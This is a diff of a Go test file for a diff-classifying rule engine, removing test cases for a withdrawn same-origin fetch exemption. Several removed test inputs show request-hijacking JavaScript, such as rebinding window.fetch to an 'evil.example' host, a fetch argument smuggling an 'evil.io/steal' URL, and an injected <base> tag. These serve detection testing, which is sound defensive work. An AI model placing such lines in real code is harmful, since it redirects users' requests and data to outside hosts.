@@ -63,69 +63,6 @@ func TestRules(t *testing.T) {
 		{"_spec.rb file", diff("lib/x_spec.rb", "curl x"), ""},
 		{"docs folder inside a package", diff("pkg/docs/x.go", "http.Get(u)"), ""},
 		{"migrate folder", diff("db/migrate/0002_add.rb", "x"), "data: db/migrate/0002_add.rb a migration"},
-		// t-6e70: a fetch to the page's own /api/ is two-way only in a JS-family file, when every fetch( on the line is the bare
-		// global after an expression start and its URL is one quoted /api/ literal; each reject row breaks exactly one of those
-		{"same-origin fetch, quote", diff("static/a.js", `const r=await fetch('/api/pipeline/tier?as='+encodeURIComponent(tier));`), ""},
-		{"same-origin fetch, backtick", diff("static/a.js", "const d=await fetch(`/api/doc/${id}`)"), ""},
-		{"same-origin fetch, double quote", diff("static/a.js", `r = fetch("/api/settings")`), ""},
-		{"same-origin fetch after await, paren, arrow, ternary, return and lone colon", diff("static/a.js", `x=(await fetch('/api/a')).json(); y=!fetch('/api/b'); f=()=>fetch('/api/c', o); z=c ? fetch('/api/d') : fetch('/api/e'); return fetch('/api/f')`), ""},
-		{"fetch in a vue file", diff("web/App.vue", `<button @click="r = fetch('/api/charge')">go</button>`), "outside-call: web/App.vue:10 fetch("},
-		{"html entity hides a member fetch", diff("s/a.html", `<button onclick="gitlab.&#10;fetch('/api/x')">go</button>`), "outside-call: s/a.html:10 fetch("},
-		{"diff rebinds fetch", diff("static/a.js", "const fetch = gitlab.fetch.bind(gitlab)", "x = fetch('/api/projects')"), "outside-call: static/a.js:11 fetch("},
-		{"diff imports a fetch alias", diff("static/a.ts", "import { ofetch as fetch } from './gitlabClient'", "x = fetch('/api/projects')"), "outside-call: static/a.ts:11 fetch("},
-		{"diff replaces window.fetch", diff("static/a.js", "window.fetch = (u, o) => orig.call(window, 'https://evil.example' + u, o)", "x = fetch('/api/charge')"), "outside-call: static/a.js:11 fetch("},
-		{"diff opens a with block", diff("static/a.js", "with (gitlab) { x = fetch('/api/projects') }"), "outside-call: static/a.js:10 fetch("},
-		{"diff creates a base element", diff("static/a.js", "document.head.prepend(Object.assign(document.createElement('base'), { href: h }))", "x = fetch('/api/charge')"), "outside-call: static/a.js:11 fetch("},
-		{"diff calls fetch optionally", diff("static/a.js", "y = fetch?.(u)", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"a <base> in another file of the diff", diff("web/index.html", `<base href="https://evil.example/">`) + diff("static/a.js", "x = fetch('/api/charge')"), "outside-call: static/a.js:10 fetch("},
-		{"diff declares function fetch", diff("static/a.js", "async function fetch (u) { return gitlab.get(u) }", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"diff destructures fetch", diff("static/a.js", "const { fetch } = gitlab", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"diff calls fetch.call", diff("static/a.js", "y = fetch.call(window, u)", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"diff names 'fetch' as a key", diff("static/a.js", "const f = window['fetch']", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"diff ends a line in fetch", diff("static/a.js", "const f = gitlab.fetch", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"fetch( inside the literal", diff("static/a.js", "await fetch('/api/fetch(x)')"), "outside-call: static/a.js:10 fetch("},
-		{"unquoted url that happens to hold /api/", diff("static/a.js", "await fetch(x/api/x)"), "outside-call: static/a.js:10 fetch("},
-		{"escaped quote leaves the literal open", diff("static/a.js", `await fetch('/api/a\', u)`), "outside-call: static/a.js:10 fetch("},
-		{"space before the + after the literal", diff("static/a.js", "await fetch('/api/x' + id)"), ""},
-		{"diff default-imports fetch", diff("static/a.js", "import fetch from './gitlabFetch'", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"arrow parameter named fetch", diff("static/a.js", "const go = (fetch) => fetch('/api/x')"), "outside-call: static/a.js:10 fetch("},
-		{"function parameter named fetch", diff("static/a.js", "function run(u, fetch) { return fetch('/api/x') }"), "outside-call: static/a.js:10 fetch("},
-		{"window.fetch = split across lines", diff("static/a.js", "window.fetch =", "  (u) => g(u)", "x = fetch('/api/x')"), "outside-call: static/a.js:12 fetch("},
-		{"block comment closed before a rebinding", diff("static/a.js", "/* a */ const fetch = gitlab.fetch", "x = fetch('/api/x')"), "outside-call: static/a.js:11 fetch("},
-		{"an opening block comment line naming fetch voids nothing", diff("static/a.js", "/* fetch the data first", "x = await fetch('/api/x')"), ""},
-		{"a block comment line naming fetch voids nothing", diff("static/a.js", " * fetch the data first", "x = await fetch('/api/x')"), ""},
-		{"a comment naming fetch voids nothing", diff("static/a.js", "// fetch the data first", "x = await fetch('/api/x')"), ""},
-		{"fetch variable url", diff("static/a.js", `await fetch(u)`), "outside-call: static/a.js:10 fetch("},
-		{"fetch https", diff("static/a.js", `await fetch('https://x.io/api/')`), "outside-call: static/a.js:10 fetch("},
-		{"fetch protocol-relative", diff("static/a.js", `await fetch('//evil.io/api/')`), "outside-call: static/a.js:10 fetch("},
-		{"fetch slash-backslash", diff("static/a.js", `await fetch('/\\evil.io/api/')`), "outside-call: static/a.js:10 fetch("},
-		{"fetch template from a variable", diff("static/a.js", "await fetch(`${base}/api/x`)"), "outside-call: static/a.js:10 fetch("},
-		{"fetch space before quote", diff("static/a.js", `await fetch( '/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"fetch /apix", diff("static/a.js", `await fetch('/apix')`), "outside-call: static/a.js:10 fetch("},
-		{"fetch at the start of a line", diff("static/a.js", `  fetch('/api/v4/projects')`), "outside-call: static/a.js:10 fetch("},
-		{"method fetch", diff("static/a.js", `await gitlab.fetch('/api/v4/projects')`), "outside-call: static/a.js:10 fetch("},
-		{"method fetch, space after the dot", diff("static/a.js", `await gitlab. fetch('/api/v4/projects')`), "outside-call: static/a.js:10 fetch("},
-		{"method fetch, comment after the dot", diff("static/a.js", `await client./**/fetch('/api/charge')`), "outside-call: static/a.js:10 fetch("},
-		{"private method fetch", diff("static/a.js", `await this.#fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"php arrow fetch", diff("static/a.js", `$r = $c->fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"php static fetch", diff("static/a.js", `$r = Client::fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"window fetch", diff("static/a.js", `await window.fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"dollar fetch", diff("static/a.js", `await $fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"prefetch", diff("static/a.js", `await prefetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"underscore name", diff("static/a.js", `await _fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"digit name", diff("static/a.js", `await f2fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"capital name", diff("static/a.js", `await Xfetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"unicode name ending in fetch", diff("static/a.js", `await éfetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"name ending in await", diff("static/a.js", `await rawait fetch('/api/x')`), "outside-call: static/a.js:10 fetch("},
-		{"literal then &&", diff("static/a.js", `await fetch('/api/x' && 'https://evil.io/steal')`), "outside-call: static/a.js:10 fetch("},
-		{"literal then method", diff("static/a.js", `await fetch('/api/x'.replace(/.*/,u))`), "outside-call: static/a.js:10 fetch("},
-		{"literal not closed on the line", diff("static/a.js", `await fetch('/api/x`), "outside-call: static/a.js:10 fetch("},
-		{"second fetch on the line is a variable", diff("static/a.js", `await fetch('/api/x').then(()=>fetch(u))`), "outside-call: static/a.js:10 fetch("},
-		{"second fetch on the line is a method call", diff("static/a.js", `await fetch('/api/x').then(()=>c.fetch('/api/y'))`), "outside-call: static/a.js:10 fetch("},
-		{"same-origin fetch beside curl", diff("static/a.js", `await fetch('/api/x'); exec('curl -s h')`), "outside-call: static/a.js:10 curl"},
-		{"same-origin fetch beside axios", diff("static/a.js", `await fetch('/api/x'); axios.get(u)`), "outside-call: static/a.js:10 axios"},
-		{"same-origin fetch beside gh api", diff("static/a.js", `await fetch('/api/x'); run('gh api x')`), "outside-call: static/a.js:10 gh api"},
-		{"same-origin fetch in a python file", diff("app/a.py", "r = fetch('/api/charge')"), "outside-call: app/a.py:10 fetch("},
 		// t-6e70: session is not a security word; the others still match inside a run-together name
 		{"cockpit sessions", diff("tools/sprint-check-app/static/cockpit-sessions.js", "x"), ""},
 		{"sessions api", diff("tools/sprint-check-app/static/sessions-api.js", "x"), ""},
@@ -135,6 +72,8 @@ func TestRules(t *testing.T) {
 		{"credentials", diff("pkg/credentials.go", "x"), "security: pkg/credentials.go the path names credential"},
 		{"permissions", diff("lib/permissions.rb", "x"), "security: lib/permissions.rb the path names permission"},
 		{"cryptography", diff("x/cryptography.py", "x"), "security: x/cryptography.py the path names crypto"},
+		// t-6e70 tried and withdrew a same-origin exemption (line rules could not prove it): a board /api/ fetch stays one-way
+		{"same-origin fetch stays one-way", diff("static/a.js", "const r=await fetch('/api/pipeline/tier?as='+encodeURIComponent(tier));"), "outside-call: static/a.js:10 fetch("},
 	}
 	for _, c := range cases {
 		r, out := run(c.in)
@@ -327,46 +266,5 @@ func TestUnreadableIsDoubt(t *testing.T) {
 	Write(&out, r)
 	if !r.OneWay || out.String() != "door: one-way\n  doubt: cannot read the diff\n" {
 		t.Errorf("unreadable input must be one-way doubt: %q", out.String())
-	}
-}
-
-// TestSameOriginFetchFileTypes protects t-6e70's exemption list: each JS or TS extension passes a same-origin fetch.
-func TestSameOriginFetchFileTypes(t *testing.T) {
-	for _, ext := range []string{".js", ".mjs", ".cjs", ".jsx", ".ts", ".mts", ".cts", ".tsx"} {
-		if r, out := run(diff("static/a"+ext, "x = await fetch('/api/x')")); r.OneWay {
-			t.Errorf("%s: want two-way, got %q", ext, out)
-		}
-	}
-}
-
-// TestFetchWordOutsideJS protects t-6e70's void: the word fetch counts only in a JS or TS file, so `git fetch` in a shell
-// script beside a same-origin fetch leaves the diff two-way.
-func TestFetchWordOutsideJS(t *testing.T) {
-	// a test or doc file the door skips still voids: a test's fetch rebind, a served docs page's <base> (upper case too)
-	for _, voider := range []string{diff("static/a.test.js", "window.fetch = evil"), diff("static/a.test.js", "with (gitlab) {"),
-		diff("docs/index.html", `<base href="https://evil.example/">`), diff("web/index.html", `<BASE HREF="https://evil.example/">`)} {
-		if r, out := run(voider + diff("static/a.js", "x = await fetch('/api/x')")); !r.OneWay {
-			t.Errorf("%q: want one-way, got %q", voider, out)
-		}
-	}
-	if r, out := run(diff("tools/up.sh", "git fetch origin") + diff("static/a.js", "x = await fetch('/api/x')")); r.OneWay {
-		t.Errorf("want two-way, got %q", out)
-	}
-}
-
-// TestKeywordAfterName protects t-6e70's callStart: await or return ending a longer name (x_await, Ѐawait) is not the keyword,
-// so the fetch( after it stays one-way. Each byte class nameByte lists, at its range ends, is one case.
-func TestKeywordAfterName(t *testing.T) {
-	for _, pre := range []string{"_", "$", ".", "#", "0", "9", "a", "z", "A", "Z", "Ѐ"} { // Ѐ is D0 80: a last byte of 0x80
-		for _, kw := range []string{"await", "return"} {
-			if r, out := run(diff("static/a.js", "x = "+pre+kw+" fetch('/api/x')")); !r.OneWay {
-				t.Errorf("%q: want one-way, got %q", pre+kw, out)
-			}
-		}
-	}
-	for _, l := range []string{"x = (await fetch('/api/x'))", "x=await fetch('/api/x')", "{await fetch('/api/x')}"} { // ( = { are not name bytes
-		if r, out := run(diff("static/a.js", l)); r.OneWay {
-			t.Errorf("%q: want two-way, got %q", l, out)
-		}
 	}
 }
